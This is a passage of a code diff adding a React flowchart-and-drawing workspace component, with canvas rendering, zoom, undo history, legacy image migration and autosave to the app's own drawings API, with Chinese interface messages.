+    if (line) lines.push(line)
+  }
+  return lines.length ? lines : ['']
+}
+
+function DrawingWorkspace() {
+  const [confirm, confirmModal] = useConfirm()
+  const [items, setItems] = useState([])
+  const [selectedId, setSelectedId] = useState('')
+  const [title, setTitle] = useState('')
+  const [tool, setTool] = useState('select')
+  const [color, setColor] = useState(DRAWING_DEFAULT_COLOR)
+  const [brush, setBrush] = useState(4)
+  const [fontSize, setFontSize] = useState(24)
+  const [nodeText, setNodeText] = useState('')
+  const [edgeLabel, setEdgeLabel] = useState('')
+  const [dirty, setDirty] = useState(false)
+  const [saving, setSaving] = useState(false)
+  const [busy, setBusy] = useState(false)
+  const [message, setMessage] = useState('')
+  const [selection, setSelection] = useState(null)
+  const [edgeStartId, setEdgeStartId] = useState('')
+  const [inlineEdit, setInlineEdit] = useState(null)
+  const [zoom, setZoom] = useState(1)
+  const [canvasSize, setCanvasSize] = useState({ w: FLOW_CANVAS_W, h: FLOW_CANVAS_H })
+  const [, setHistoryTick] = useState(0)
+  const canvasRef = useRef(null)
+  const inlineEditorRef = useRef(null)
+  const inlineCancelRef = useRef(false)
+  const toolRef = useRef('select')
+  const canvasWrapRef = useRef(null)
+  const selectedIdRef = useRef('')
+  const titleRef = useRef('')
+  const drawingImageRef = useRef('')
+  const sceneRef = useRef(createFlowScene())
+  const selectionRef = useRef(null)
+  const edgeStartIdRef = useRef('')
+  const baseImageObjRef = useRef(null)
+  const gridCanvasRef = useRef(null)
+  const hasChangesRef = useRef(false)
+  const changeVersionRef = useRef(0)
+  const savingRef = useRef(false)
+  const dragRef = useRef({ active: false, id: '', offsetX: 0, offsetY: 0 })
+  const currentStrokeRef = useRef(null)
+  const eraserRef = useRef(false)
+  const panningRef = useRef({ active: false, startX: 0, startY: 0, scrollLeft: 0, scrollTop: 0 })
+  const connectRef = useRef({ active: false, fromId: '', fromSide: 'right', targetId: '', pointer: { x: 0, y: 0 } })
+  const resizeRef = useRef({ active: false, id: '', startX: 0, startY: 0, w: 0, h: 0 })
+  const historyRef = useRef({ past: [], future: [] })
+  const eraserPushedRef = useRef(false)
+  const zoomRef = useRef(1)
+  const zoomAnchorRef = useRef(null)
+  const canvasSizeRef = useRef({ w: FLOW_CANVAS_W, h: FLOW_CANVAS_H })
+  const pendingViewShiftRef = useRef(null)
+  toolRef.current = tool
+  zoomRef.current = zoom
+  canvasSizeRef.current = canvasSize
+
+  const request = useCallback(async (url, options = {}) => {
+    const res = await fetch(url, {
+      ...options,
+      headers: { 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '', ...(options.headers || {}) },
+    })
+    const data = await res.json().catch(() => ({}))
+    if (!res.ok || data.ok === false) throw new Error(data.error || `HTTP ${res.status}`)
+    return data
+  }, [])
+
+  const ensureGridCanvas = useCallback(() => {
+    if (gridCanvasRef.current) return gridCanvasRef.current
+    const tile = document.createElement('canvas')
+    tile.width = FLOW_GRID * 5
+    tile.height = FLOW_GRID * 5
+    const g = tile.getContext('2d')
+    for (let row = 0; row < 5; row += 1) {
+      for (let col = 0; col < 5; col += 1) {
+        const x = 12 + col * FLOW_GRID
+        const y = 12 + row * FLOW_GRID
+        const major = col === 0 && row === 0
+        g.fillStyle = major ? '#2b536d' : '#1a3144'
+        g.beginPath()
+        g.arc(x, y, major ? 1.9 : 1.15, 0, Math.PI * 2)
+        g.fill()
+      }
+    }
+    gridCanvasRef.current = tile
+    return tile
+  }, [])
+
+  const renderScene = useCallback(() => {
+    const canvas = canvasRef.current
+    if (!canvas) return
+    const ctx = canvas.getContext('2d')
+    const scene = sceneRef.current
+    const uiScale = 1 / (zoomRef.current || 1)
+    ctx.save()
+    ctx.setTransform(1, 0, 0, 1, 0, 0)
+    const { w: canvasW, h: canvasH } = canvasSizeRef.current
+    ctx.fillStyle = DRAWING_BG
+    ctx.fillRect(0, 0, canvasW, canvasH)
+    const base = baseImageObjRef.current
+    if (base && base.complete && base.naturalWidth) {
+      ctx.drawImage(
+        base,
+        Number(scene.baseImageX) || 0,
+        Number(scene.baseImageY) || 0,
+        Number(scene.baseImageW) || canvasW,
+        Number(scene.baseImageH) || canvasH,
+      )
+    }
+    const gridPattern = ctx.createPattern(ensureGridCanvas(), 'repeat')
+    if (gridPattern) {
+      ctx.fillStyle = gridPattern
+      ctx.fillRect(0, 0, canvasW, canvasH)
+    }
+    const nodeMap = new Map(scene.nodes.map(node => [node.id, node]))
+    const edgeGeometry = new Map()
+    const drawArrowPolyline = (points, color, width = 2.6, dashed = false) => {
+      if (!points || points.length < 2) return
+      ctx.save()
+      ctx.strokeStyle = color
+      ctx.fillStyle = color
+      ctx.lineWidth = width
+      ctx.lineCap = 'round'
+      ctx.lineJoin = 'round'
+      if (dashed) ctx.setLineDash([8, 6])
+      ctx.beginPath()
+      ctx.moveTo(points[0].x, points[0].y)
+      for (let i = 1; i < points.length; i += 1) ctx.lineTo(points[i].x, points[i].y)
+      ctx.stroke()
+      const last = points[points.length - 1]
+      const prev = points[points.length - 2]
+      const angle = Math.atan2(last.y - prev.y, last.x - prev.x)
+      const head = Math.max(12, width * 5)
+      ctx.setLineDash([])
+      ctx.beginPath()
+      ctx.moveTo(last.x, last.y)
+      ctx.lineTo(last.x - head * Math.cos(angle - 0.48), last.y - head * Math.sin(angle - 0.48))
+      ctx.moveTo(last.x, last.y)
+      ctx.lineTo(last.x - head * Math.cos(angle + 0.48), last.y - head * Math.sin(angle + 0.48))
+      ctx.stroke()
+      ctx.restore()
+    }
+    for (const edge of scene.edges) {
+      const geometry = flowEdgeGeometry(edge, nodeMap)
+      if (!geometry) continue
+      edgeGeometry.set(edge.id, geometry)
+      const edgeColor = edge.color || DRAWING_DEFAULT_COLOR
+      drawArrowPolyline(geometry.points, edgeColor, 2.6)
+      if (edge.label) {
+        const mid = flowPolylineMidpoint(geometry.points)
+        ctx.save()
+        ctx.font = '14px sans-serif'
+        ctx.textAlign = 'center'
+        ctx.textBaseline = 'middle'
+        const textWidth = ctx.measureText(edge.label).width
+        ctx.fillStyle = '#050b12'
+        ctx.fillRect(mid.x - textWidth / 2 - 6, mid.y - 11, textWidth + 12, 22)
+        ctx.fillStyle = edgeColor
+        ctx.fillText(edge.label, mid.x, mid.y)
+        ctx.restore()
+      }
+    }
+    for (const node of scene.nodes) {
+      const nodeColor = node.color || DRAWING_DEFAULT_COLOR
+      const nodeFontSize = Number(node.fontSize) || 18
+      if (node.type === 'text') {
+        ctx.save()
+        ctx.fillStyle = nodeColor
+        ctx.font = `${nodeFontSize}px sans-serif`
+        ctx.textAlign = 'left'
+        ctx.textBaseline = 'top'
+        String(node.text || '').split('\n').forEach((line, index) => ctx.fillText(line, node.x, node.y + index * nodeFontSize * 1.35))
+        ctx.restore()
+        continue
+      }
+      ctx.save()
+      traceFlowShape(ctx, node)
+      ctx.fillStyle = drawingRgba(nodeColor, 0.14)
+      ctx.fill()
+      ctx.strokeStyle = nodeColor
+      ctx.lineWidth = 2.6
+      ctx.lineJoin = 'round'
+      ctx.stroke()
+      if (node.type === 'node_database') {
+        const ry = Math.min(18, node.h * 0.18)
+        ctx.beginPath()
+        ctx.ellipse(node.x + node.w / 2, node.y + ry, node.w / 2, ry, 0, 0, Math.PI * 2)
+        ctx.stroke()
+      }
+      ctx.fillStyle = nodeColor
+      ctx.font = `${nodeFontSize}px sans-serif`
+      ctx.textAlign = 'center'
+      ctx.textBaseline = 'middle'
+      const lines = flowWrapText(ctx, String(node.text || ''), Math.max(30, node.w - 26))
+      const lineHeight = nodeFontSize * 1.25
+      const startY = node.y + node.h / 2 - ((lines.length - 1) * lineHeight) / 2
+      lines.forEach((line, index) => ctx.fillText(line, node.x + node.w / 2, startY + index * lineHeight))
+      ctx.restore()
+    }
+    const drawStroke = (stroke) => {
+      if (!stroke?.points?.length) return
+      ctx.save()
+      ctx.strokeStyle = stroke.color || DRAWING_DEFAULT_COLOR
+      ctx.lineWidth = Number(stroke.width) || 4
+      ctx.lineCap = 'round'
+      ctx.lineJoin = 'round'
+      ctx.beginPath()
+      stroke.points.forEach((pt, index) => {
+        if (index === 0) ctx.moveTo(pt[0], pt[1])
+        else ctx.lineTo(pt[0], pt[1])
+      })
+      ctx.stroke()
+      ctx.restore()
+    }
+    for (const stroke of scene.strokes) drawStroke(stroke)
+    if (currentStrokeRef.current) drawStroke(currentStrokeRef.current)
+    const selected = selectionRef.current
+    if (selected?.type === 'node') {
+      const node = nodeMap.get(selected.id)
+      if (node) {
+        ctx.save()
+        const selectionPad = 7 * uiScale
+        ctx.strokeStyle = '#5fe7ff'
+        ctx.lineWidth = Math.max(1, 1.8 * uiScale)
+        ctx.setLineDash([7 * uiScale, 5 * uiScale])
+        ctx.strokeRect(node.x - selectionPad, node.y - selectionPad, node.w + selectionPad * 2, node.h + selectionPad * 2)
+        ctx.restore()
+        if (toolRef.current === 'select') {
+          ctx.save()
+          for (const side of ['left', 'right', 'top', 'bottom']) {
+            const anchor = flowSideAnchor(node, side)
+            ctx.beginPath()
+            ctx.arc(anchor.x, anchor.y, 7.5 * uiScale, 0, Math.PI * 2)
+            ctx.fillStyle = '#5fe7ff'
+            ctx.fill()
+            ctx.strokeStyle = '#04101a'
+            ctx.lineWidth = 2 * uiScale
+            ctx.stroke()
+          }
+          const resizeSize = 14 * uiScale
+          ctx.fillStyle = '#ffd166'
+          ctx.fillRect(node.x + node.w - resizeSize / 2, node.y + node.h - resizeSize / 2, resizeSize, resizeSize)
+          ctx.strokeStyle = '#04101a'
+          ctx.lineWidth = 2 * uiScale
+          ctx.strokeRect(node.x + node.w - resizeSize / 2, node.y + node.h - resizeSize / 2, resizeSize, resizeSize)
+          ctx.restore()
+        }
+      }
+    } else if (selected?.type === 'edge') {
+      const geometry = edgeGeometry.get(selected.id)
+      if (geometry) {
+        ctx.save()
+        ctx.strokeStyle = '#5fe7ff'
+        ctx.lineWidth = 5 * uiScale
+        ctx.setLineDash([8 * uiScale, 6 * uiScale])
+        ctx.beginPath()
+        ctx.moveTo(geometry.points[0].x, geometry.points[0].y)
+        for (let i = 1; i < geometry.points.length; i += 1) ctx.lineTo(geometry.points[i].x, geometry.points[i].y)
+        ctx.stroke()
+        ctx.restore()
+      }
+    }
+    if (edgeStartIdRef.current) {
+      const node = nodeMap.get(edgeStartIdRef.current)
+      if (node) {
+        ctx.save()
+        ctx.strokeStyle = '#ffd166'
+        ctx.lineWidth = 2 * uiScale
+        ctx.setLineDash([6 * uiScale, 4 * uiScale])
+        const startPad = 8 * uiScale
+        ctx.strokeRect(node.x - startPad, node.y - startPad, node.w + startPad * 2, node.h + startPad * 2)
+        ctx.restore()
+      }
+    }
+    if (connectRef.current.active) {
+      const from = nodeMap.get(connectRef.current.fromId)
+      if (from) {
+        const start = flowSideAnchor(from, connectRef.current.fromSide)
+        const target = connectRef.current.targetId ? nodeMap.get(connectRef.current.targetId) : null
+        let points
+        let targetSide = ''
+        if (target) {
+          targetSide = flowNearestSide(target, start)
+          const end = flowSideAnchor(target, targetSide)
+          points = flowOrthogonalPoints(start, connectRef.current.fromSide, end, targetSide)
+        } else {
+          const end = connectRef.current.pointer
+          const startHorizontal = connectRef.current.fromSide === 'left' || connectRef.current.fromSide === 'right'
+          points = flowDedupePoints(startHorizontal
+            ? [start, { x: end.x, y: start.y }, end]
+            : [start, { x: start.x, y: end.y }, end])
+        }
+        drawArrowPolyline(points, '#5fe7ff', 2.4, true)
+        if (target) {
+          ctx.save()
+          ctx.strokeStyle = '#8bffb5'
+          ctx.lineWidth = 2.2 * uiScale
+          ctx.setLineDash([7 * uiScale, 4 * uiScale])
+          const targetPad = 9 * uiScale
+          ctx.strokeRect(target.x - targetPad, target.y - targetPad, target.w + targetPad * 2, target.h + targetPad * 2)
+          ctx.restore()
+        }
+      }
+    }
+    ctx.restore()
+  }, [ensureGridCanvas])
+
+  useEffect(() => {
+    renderScene()
+  }, [tool, selection, renderScene])
+
+  const centerCanvasView = useCallback(() => {
+    const wrap = canvasWrapRef.current
+    if (!wrap) return
+    const left = Math.max(0, (wrap.scrollWidth - wrap.clientWidth) / 2)
+    const top = Math.max(0, (wrap.scrollHeight - wrap.clientHeight) / 2)
+    wrap.scrollLeft = left
+    wrap.scrollTop = top
+  }, [])
+
+  const applyZoomAround = useCallback((nextZoom, clientX, clientY) => {
+    const wrap = canvasWrapRef.current
+    if (!wrap) return
+    const oldZoom = zoomRef.current
+    const targetZoom = Math.max(FLOW_MIN_ZOOM, Math.min(FLOW_MAX_ZOOM, nextZoom))
+    if (Math.abs(targetZoom - oldZoom) < 0.001) return
+    const rect = wrap.getBoundingClientRect()
+    const offsetX = clientX - rect.left
+    const offsetY = clientY - rect.top
+    const stageX = wrap.scrollLeft + offsetX
+    const stageY = wrap.scrollTop + offsetY
+    zoomAnchorRef.current = {
+      offsetX,
+      offsetY,
+      canvasX: (stageX - FLOW_CANVAS_MARGIN * oldZoom) / oldZoom,
+      canvasY: (stageY - FLOW_CANVAS_MARGIN * oldZoom) / oldZoom,
+    }
+    zoomRef.current = targetZoom
+    setZoom(targetZoom)
+  }, [])
+
+  const zoomFromCenter = useCallback((factor) => {
+    const wrap = canvasWrapRef.current
+    if (!wrap) return
+    const rect = wrap.getBoundingClientRect()
+    applyZoomAround(zoomRef.current * factor, rect.left + wrap.clientWidth / 2, rect.top + wrap.clientHeight / 2)
+  }, [applyZoomAround])
+
+  const resetZoom = useCallback(() => {
+    zoomAnchorRef.current = null
+    zoomRef.current = 1
+    setZoom(1)
+    requestAnimationFrame(() => requestAnimationFrame(centerCanvasView))
+  }, [centerCanvasView])
+
+  useEffect(() => {
+    const anchor = zoomAnchorRef.current
+    if (!anchor) return undefined
+    const frame = requestAnimationFrame(() => {
+      const wrap = canvasWrapRef.current
+      if (!wrap) return
+      const stageX = FLOW_CANVAS_MARGIN * zoom + anchor.canvasX * zoom
+      const stageY = FLOW_CANVAS_MARGIN * zoom + anchor.canvasY * zoom
+      wrap.scrollLeft = stageX - anchor.offsetX
+      wrap.scrollTop = stageY - anchor.offsetY
+      zoomAnchorRef.current = null
+    })
+    return () => cancelAnimationFrame(frame)
+  }, [zoom])
+
+  useEffect(() => {
+    const wrap = canvasWrapRef.current
+    if (!wrap) return undefined
+    const onWheel = (event) => {
+      const unit = event.deltaMode === 1 ? 16 : event.deltaMode === 2 ? wrap.clientHeight : 1
+      if (event.shiftKey && !event.ctrlKey && !event.metaKey) {
+        event.preventDefault()
+        const horizontal = Math.abs(event.deltaX) > Math.abs(event.deltaY) ? event.deltaX : event.deltaY
+        wrap.scrollLeft += horizontal * unit
+        return
+      }
+      event.preventDefault()
+      const delta = event.deltaY * unit
+      const factor = Math.exp(-delta * 0.0015)
+      applyZoomAround(zoomRef.current * factor, event.clientX, event.clientY)
+    }
+    wrap.addEventListener('wheel', onWheel, { passive: false })
+    return () => wrap.removeEventListener('wheel', onWheel)
+  }, [applyZoomAround])
+
+  useEffect(() => {
+    canvasSizeRef.current = canvasSize
+    const canvas = canvasRef.current
+    if (canvas && (canvas.width !== canvasSize.w || canvas.height !== canvasSize.h)) {
+      canvas.width = canvasSize.w
+      canvas.height = canvasSize.h
+      gridCanvasRef.current = null
+    }
+    renderScene()
+    if (pendingViewShiftRef.current) {
+      requestAnimationFrame(() => {
+        const latest = pendingViewShiftRef.current
+        const wrap = canvasWrapRef.current
+        if (wrap && latest) {
+          wrap.scrollLeft += latest.dx
+          wrap.scrollTop += latest.dy
+        }
+        pendingViewShiftRef.current = null
+      })
+    }
+  }, [canvasSize, renderScene])
+
+  const markDirty = useCallback(() => {
+    changeVersionRef.current += 1
+    if (!hasChangesRef.current) {
+      hasChangesRef.current = true
+      setDirty(true)
+    }
+  }, [])
+
+  const ensureCanvasArea = useCallback((minX, minY, maxX, maxY) => {
+    const size = canvasSizeRef.current
+    let addLeft = 0
+    let addTop = 0
+    let addRight = 0
+    let addBottom = 0
+    if (minX < 0) addLeft = Math.max(1, Math.ceil((-minX) / FLOW_CANVAS_W)) * FLOW_CANVAS_W
+    if (minY < 0) addTop = Math.max(1, Math.ceil((-minY) / FLOW_CANVAS_H)) * FLOW_CANVAS_H
+    if (maxX > size.w) addRight = Math.max(1, Math.ceil((maxX - size.w) / FLOW_CANVAS_W)) * FLOW_CANVAS_W
+    if (maxY > size.h) addBottom = Math.max(1, Math.ceil((maxY - size.h) / FLOW_CANVAS_H)) * FLOW_CANVAS_H
+    if (!addLeft && !addTop && !addRight && !addBottom) {
+      return { addLeft: 0, addTop: 0, addRight: 0, addBottom: 0, width: size.w, height: size.h, expanded: false }
+    }
+    const scene = sceneRef.current
+    if (addLeft || addTop) {
+      for (const node of scene.nodes) {
+        node.x += addLeft
+        node.y += addTop
+      }
+      for (const stroke of scene.strokes) {
+        stroke.points = stroke.points.map(point => [point[0] + addLeft, point[1] + addTop])
+      }
+      if (scene.baseImage) {
+        scene.baseImageX = (Number(scene.baseImageX) || 0) + addLeft
+        scene.baseImageY = (Number(scene.baseImageY) || 0) + addTop
+      }
+    }
+    const next = { w: size.w + addLeft + addRight, h: size.h + addTop + addBottom }
+    scene.canvas = next
+    canvasSizeRef.current = next
+    gridCanvasRef.current = null
+    setCanvasSize(next)
+    if (addLeft || addTop) {
+      const previous = pendingViewShiftRef.current || { dx: 0, dy: 0, canvasDx: 0, canvasDy: 0 }
+      pendingViewShiftRef.current = {
+        dx: previous.dx + addLeft * (zoomRef.current || 1),
+        dy: previous.dy + addTop * (zoomRef.current || 1),
+        canvasDx: (previous.canvasDx || 0) + addLeft,
+        canvasDy: (previous.canvasDy || 0) + addTop,
+      }
+    }
+    return { addLeft, addTop, addRight, addBottom, width: next.w, height: next.h, expanded: true }
+  }, [])
+
+  const bumpHistory = useCallback(() => {
+    setHistoryTick(value => value + 1)
+  }, [])
+
+  const pushHistory = useCallback(() => {
+    const history = historyRef.current
+    history.past.push(JSON.stringify(sceneRef.current))
+    if (history.past.length > 60) history.past.shift()
+    history.future = []
+    bumpHistory()
+  }, [bumpHistory])
+
+  const loadSceneSnapshot = useCallback((raw) => {
+    let parsed
+    try { parsed = JSON.parse(raw) } catch { return }
+    sceneRef.current = normalizeFlowScene(parsed)
+    const nextCanvas = { ...sceneRef.current.canvas }
+    canvasSizeRef.current = nextCanvas
+    gridCanvasRef.current = null
+    setCanvasSize(nextCanvas)
+    pendingViewShiftRef.current = null
+    selectionRef.current = null
+    setSelection(null)
+    setInlineEdit(null)
+    edgeStartIdRef.current = ''
+    setEdgeStartId('')
+    currentStrokeRef.current = null
+    dragRef.current = { active: false, id: '', offsetX: 0, offsetY: 0, historyPushed: false }
+    resizeRef.current = { active: false, id: '', startX: 0, startY: 0, w: 0, h: 0, historyPushed: false }
+    connectRef.current = { active: false, fromId: '', fromSide: 'right', targetId: '', pointer: { x: 0, y: 0 } }
+    baseImageObjRef.current = null
+    const baseImage = sceneRef.current.baseImage
+    if (baseImage) {
+      const image = new Image()
+      image.onload = () => {
+        baseImageObjRef.current = image
+        renderScene()
+      }
+      image.src = baseImage
+    }
+    renderScene()
+  }, [renderScene])
+
+  const undo = useCallback(() => {
+    const history = historyRef.current
+    if (!history.past.length) {
+      setMessage('没有可撤销的操作')
+      return
+    }
+    history.future.push(JSON.stringify(sceneRef.current))
+    const snapshot = history.past.pop()
+    loadSceneSnapshot(snapshot)
+    markDirty()
+    bumpHistory()
+    setMessage('已撤销')
+  }, [loadSceneSnapshot, markDirty, bumpHistory])
+
+  const redo = useCallback(() => {
+    const history = historyRef.current
+    if (!history.future.length) {
+      setMessage('没有可重做的操作')
+      return
+    }
+    history.past.push(JSON.stringify(sceneRef.current))
+    if (history.past.length > 60) history.past.shift()
+    const snapshot = history.future.pop()
+    loadSceneSnapshot(snapshot)
+    markDirty()
+    bumpHistory()
+    setMessage('已重做')
+  }, [loadSceneSnapshot, markDirty, bumpHistory])
+
+  const applySelection = useCallback((next) => {
+    selectionRef.current = next
+    setSelection(next)
+    renderScene()
+  }, [renderScene])
+
+  const hitFlowNode = useCallback((point) => {
+    const nodes = sceneRef.current.nodes
+    for (let i = nodes.length - 1; i >= 0; i -= 1) {
+      const node = nodes[i]
+      if (point.x >= node.x && point.x <= node.x + node.w && point.y >= node.y && point.y <= node.y + node.h) return node
+    }
+    return null
+  }, [])
+
+  const hitFlowEdge = useCallback((point) => {
+    const scene = sceneRef.current
+    const nodeMap = new Map(scene.nodes.map(node => [node.id, node]))
+    for (let i = scene.edges.length - 1; i >= 0; i -= 1) {
+      const edge = scene.edges[i]
+      const geometry = flowEdgeGeometry(edge, nodeMap)
+      if (!geometry) continue
+      for (let j = 1; j < geometry.points.length; j += 1) {
+        if (flowPointSegmentDistance(point.x, point.y, geometry.points[j - 1].x, geometry.points[j - 1].y, geometry.points[j].x, geometry.points[j].y) <= 10 / (zoomRef.current || 1)) return edge
+      }
+    }
+    return null
+  }, [])
+
+  const selectDrawing = useCallback((item) => {
+    if (!item) return
+    selectedIdRef.current = item.id
+    titleRef.current = item.title || ''
+    setTool('select')
+    drawingImageRef.current = item.image || ''
+    historyRef.current = { past: [], future: [] }
+    setHistoryTick(value => value + 1)
+    zoomAnchorRef.current = null
+    zoomRef.current = 1
+    setZoom(1)
+    setSelectedId(item.id)
+    setTitle(item.title || '')
+    selectionRef.current = null
+    setSelection(null)
+    edgeStartIdRef.current = ''
+    setEdgeStartId('')
+    setInlineEdit(null)
+    currentStrokeRef.current = null
+    dragRef.current = { active: false, id: '', offsetX: 0, offsetY: 0, historyPushed: false }
+    resizeRef.current = { active: false, id: '', startX: 0, startY: 0, w: 0, h: 0, historyPushed: false }
+    connectRef.current = { active: false, fromId: '', fromSide: 'right', targetId: '', pointer: { x: 0, y: 0 } }
+    hasChangesRef.current = false
+    changeVersionRef.current = 0
+    setDirty(false)
+    setMessage('')
+    const rawScene = item.scene && typeof item.scene === 'object' && Object.keys(item.scene).length ? item.scene : null
+    if (rawScene) {
+      sceneRef.current = normalizeFlowScene(rawScene)
+      const nextCanvas = { ...sceneRef.current.canvas }
+      canvasSizeRef.current = nextCanvas
+      gridCanvasRef.current = null
+      setCanvasSize(nextCanvas)
+      pendingViewShiftRef.current = null
+      baseImageObjRef.current = null
+      if (sceneRef.current.baseImage) {
+        const image = new Image()
+        image.onload = () => {
+          if (selectedIdRef.current !== item.id) return
+          baseImageObjRef.current = image
+          renderScene()
+        }
+        image.src = sceneRef.current.baseImage
+      } else {
+        baseImageObjRef.current = null
+        renderScene()
+      }
+      requestAnimationFrame(centerCanvasView)
+      return
+    }
+    sceneRef.current = createFlowScene()
+    const blankCanvas = { ...sceneRef.current.canvas }
+    canvasSizeRef.current = blankCanvas
+    gridCanvasRef.current = null
+    setCanvasSize(blankCanvas)
+    pendingViewShiftRef.current = null
+    baseImageObjRef.current = null
+    renderScene()
+    if (item.image) {
+      const legacy = new Image()
+      legacy.onload = () => {
+        if (selectedIdRef.current !== item.id) return
+        const offscreen = document.createElement('canvas')
+        offscreen.width = FLOW_CANVAS_W
+        offscreen.height = FLOW_CANVAS_H
+        const offCtx = offscreen.getContext('2d')
+        offCtx.fillStyle = DRAWING_BG
+        offCtx.fillRect(0, 0, FLOW_CANVAS_W, FLOW_CANVAS_H)
+        offCtx.drawImage(legacy, 0, 0, FLOW_CANVAS_W, FLOW_CANVAS_H)
+        try {
+          const pixels = offCtx.getImageData(0, 0, FLOW_CANVAS_W, FLOW_CANVAS_H)
+          const data = pixels.data
+          if (data[0] > 240 && data[1] > 240 && data[2] > 240) {
+            for (let i = 0; i < data.length; i += 4) {
+              if (data[i] > 242 && data[i + 1] > 242 && data[i + 2] > 242) {
+                data[i] = 0
+                data[i + 1] = 0
+                data[i + 2] = 0
+                data[i + 3] = 255
+              }
+            }
+            offCtx.putImageData(pixels, 0, 0)
+          }
+        } catch { /* keep rendered image */ }
+        const migrated = offscreen.toDataURL('image/png')
+        sceneRef.current.baseImage = migrated
+        const image = new Image()
+        image.onload = () => {
+          if (selectedIdRef.current !== item.id) return
+          baseImageObjRef.current = image
+          renderScene()
+        }
+        image.src = migrated
+        changeVersionRef.current += 1
+        hasChangesRef.current = true
+        setDirty(true)
+        setMessage('旧版白底绘图已转换为黑底，等待自动保存')
+      }
+      legacy.src = item.image
+    }
+    requestAnimationFrame(centerCanvasView)
+  }, [renderScene, centerCanvasView])
+
+  const saveDrawingNow = useCallback(async (quiet = false) => {
+    const sid = selectedIdRef.current
+    if (!sid || savingRef.current) return
+    if (!hasChangesRef.current) {
+      if (!quiet) setMessage('没有需要保存的修改')
+      return
+    }
+    const canvas = canvasRef.current
+    const image = canvas ? canvas.toDataURL('image/png') : drawingImageRef.current
+    const version = changeVersionRef.current
+    const saveTitle = titleRef.current
+    const saveScene = sceneRef.current
+    savingRef.current = true
+    if (!quiet) setSaving(true)
+    try {
+      const data = await request(`/api/drawings/${sid}`, {
+        method: 'PUT',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ title: saveTitle, image, scene: saveScene }),
+      })
+      const updated = data.item || {}
+      if (selectedIdRef.current === sid) drawingImageRef.current = image
+      setItems(prev => prev.map(item => item.id === sid ? {
+        ...item,
+        title: saveTitle,
+        image,
+        scene: saveScene,
+        updated_at: updated.updated_at || item.updated_at,
+        size: updated.size ?? item.size,
+      } : item))
+      if (changeVersionRef.current === version) {
+        hasChangesRef.current = false
+        setDirty(false)
+      }
+      if (selectedIdRef.current === sid) setMessage(`已自动保存 · ${updated.updated_at || ''}`)
+    } catch (err) {
+      setMessage(`保存失败：${err.message}`)
+    } finally {
+      savingRef.current = false
+      if (!quiet) setSaving(false)
+    }
+  }, [request])
+
+  const createDrawing = async () => {
+    if (hasChangesRef.current) await saveDrawingNow(true)
+    setBusy(true)
+    setMessage('')
+    try {
+      const data = await request('/api/drawings', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ title: '未命名绘图' }) })
+      setItems(prev => [data.item, ...prev])
+      selectDrawing(data.item)
+      setMessage('已新建流程图')
+    } catch (err) { setMessage(err.message) } finally { setBusy(false) }
+  }
+
+  const switchDrawing = async (item) => {
+    if (!item || item.id === selectedIdRef.current) return
+    if (hasChangesRef.current) await saveDrawingNow(true)
+    selectDrawing(item)
+  }
+
+  const deleteDrawing = async () => {
+    const sid = selectedIdRef.current
+    if (!sid) return
+    if (!(await confirm(`确认删除绘图「${titleRef.current || '未命名绘图'}」？该操作不可恢复。`))) return
+    setBusy(true)
+    setMessage('')
+    try {
+      await request(`/api/drawings/${sid}`, { method: 'DELETE' })
+      const remaining = items.filter(item => item.id !== sid)
+      if (remaining.length) {
+        setItems(remaining)
+        selectDrawing(remaining[0])
+      } else {
+        const data = await request('/api/drawings', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ title: '未命名绘图' }) })
+        setItems([data.item])
+        selectDrawing(data.item)
+      }
+      setMessage('绘图已删除')
+    } catch (err) { setMessage(err.message) } finally { setBusy(false) }
+  }
+
+  useEffect(() => {
+    let alive = true
+    const init = async () => {
+      try {
+        const data = await request('/api/drawings')
+        let list = data.items || []
+        if (!list.length) {
+          const created = await request('/api/drawings', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ title: '未命名绘图' }) })
+          list = [created.item]
+        }
+        if (!alive) return
+        setItems(list)
+        selectDrawing(list[0])
+      } catch (err) { if (alive) setMessage(err.message) }
+    }
+    init()
+    return () => { alive = false }
+  }, [request, selectDrawing])
+
+  useEffect(() => {
+    const id = setInterval(() => {
+      if (selectedIdRef.current && hasChangesRef.current && !savingRef.current) void saveDrawingNow(true)
+    }, 1000)
+    return () => clearInterval(id)
+  }, [saveDrawingNow])
+
+  useEffect(() => () => {
+    if (selectedIdRef.current && hasChangesRef.current && canvasRef.current) {
+      const image = canvasRef.current.toDataURL('image/png')
+      const sid = selectedIdRef.current
+      const body = JSON.stringify({ title: titleRef.current, image, scene: sceneRef.current })
+      fetch(`/api/drawings/${sid}`, {
+        method: 'PUT',
+        headers: { 'X-Client-Key': sessionStorage.getItem('pyexec_token') || '', 'Content-Type': 'application/json' },
+        body,
+      }).catch(() => {})
+    }
+  }, [])
+
+  useEffect(() => {
+    const frame = requestAnimationFrame(centerCanvasView)
+    return () => cancelAnimationFrame(frame)
+  }, [centerCanvasView])
+
+  const pointFromEvent = (event) => {
+    const canvas = canvasRef.current
+    const rect = canvas.getBoundingClientRect()
+    const size = canvasSizeRef.current
+    const pending = pendingViewShiftRef.current
+    return {
+      x: (event.clientX - rect.left) * (size.w / rect.width) + (pending?.canvasDx || 0),
+      y: (event.clientY - rect.top) * (size.h / rect.height) + (pending?.canvasDy || 0),
+    }
+  }
+
+  const eraseAt = (point) => {
+    const radius = Math.max(12, Number(brush) * 3)
+    const remaining = sceneRef.current.strokes.filter(stroke => !stroke.points.some(pt => Math.hypot(pt[0] - point.x, pt[1] - point.y) <= radius))
+    if (remaining.length !== sceneRef.current.strokes.length) {
+      if (!eraserPushedRef.current) {
+        pushHistory()
+        eraserPushedRef.current = true
+      }
+      sceneRef.current.strokes = remaining
+      markDirty()
+      renderScene()
+    }
+  }
+
+  const deleteSelection = useCallback(() => {
+    const selected = selectionRef.current
+    if (!selected) return
+    pushHistory()
+    if (selected.type === 'node') {
+      sceneRef.current.nodes = sceneRef.current.nodes.filter(node => node.id !== selected.id)
+      sceneRef.current.edges = sceneRef.current.edges.filter(edge => edge.from !== selected.id && edge.to !== selected.id)
+      if (edgeStartIdRef.current === selected.id) {
+        edgeStartIdRef.current = ''
+        setEdgeStartId('')
+      }
+    } else if (selected.type === 'edge') {
+      sceneRef.current.edges = sceneRef.current.edges.filter(edge => edge.id !== selected.id)
+    }
+    selectionRef.current = null
+    setSelection(null)
+    setInlineEdit(null)
+    markDirty()
+    renderScene()
+    setMessage('已删除选中对象')
